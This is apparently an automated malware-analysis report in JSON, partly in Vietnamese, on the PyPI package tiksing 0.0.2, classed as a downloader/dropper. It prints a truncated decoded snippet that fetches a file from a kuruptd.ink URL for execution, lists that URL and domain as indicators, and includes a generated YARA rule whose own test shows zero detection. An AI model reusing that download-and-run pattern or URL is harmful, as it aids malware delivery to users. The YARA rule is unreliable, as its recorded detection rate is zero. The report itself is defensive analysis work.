@@ -1,0 +1,168 @@
+{
+  "package": {
+    "name": "tiksing",
+    "version": "0.0.2",
+    "sha256": "1ae42009ca55c48eaaf6f61faad13ba75b63b0be7794f238a8a8411b6ce0e1fb",
+    "files_count": 7
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Tải và chạy một tệp tin từ URL cố định lạ.",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "tiksing/__init__.py",
+        "line": 2,
+        "snippet": "import os import requests import tempfile import subprocess url = \"https://kuruptd.ink/fiaegjnkaegjhiageaij0geajb8387r5315gvvassdgvaknldv7at6.php\" tem…"
+      },
+      "evidence_ids": [
+        "E7"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://kuruptd.ink/fiaegjnkaegjhiageaij0geajb8387r5315gvvassdgvaknldv7at6.php",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "",
+        "line": 0
+      }
+    },
+    {
+      "type": "domain",
+      "value": "kuruptd.ink",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "",
+        "line": 0
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "path",
+      "value": "downloaded_python.exe",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "tiksing/__init__.py",
+        "line": 2
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI tiksing==0.0.2 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "evidence": "semgrep_scan: rule cmp198-decoded-exec-flow tại tiksing/__init__.py:2",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-decoded-exec-flow tại tiksing/__init__.py:2",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "static_facts: rule T1105 tại tiksing/__init__.py:2",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_downloader_dropper\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"1ae42009ca55c48eaaf6f61faad13ba75b63b0be7794f238a8a8411b6ce0e1fb\"\n        package = \"tiksing==0.0.2\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"kuruptd.ink\" ascii wide nocase\n        $ioc0_b64 = \"kuruptd.ink\" base64\n        $ioc1 = \"downloaded_python.exe\" ascii wide nocase\n        $ioc1_b64 = \"downloaded_python.exe\" base64\n    condition:\n        filesize < 2MB and (any of ($ioc*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 8392,
+    "seconds": 15.17,
+    "ram_peak_mb": 458.8,
+    "ram_agent_peak_mb": 128.4,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 4,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 1,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-decoded-exec-flow (other)",
+    "auto_decoded": 1,
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh",
+      "ma_giau"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 18,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 1,
+      "levels": [
+        0
+      ],
+      "level": 0,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "downloader_dropper",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 518
+    },
+    "package_subdir": "tmp/tmpxgbg07d5/tiksing"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231702_200x3/logs/20261231_010037_003383_2025-02-18-tiksing-v0.0.2.jsonl"
+}
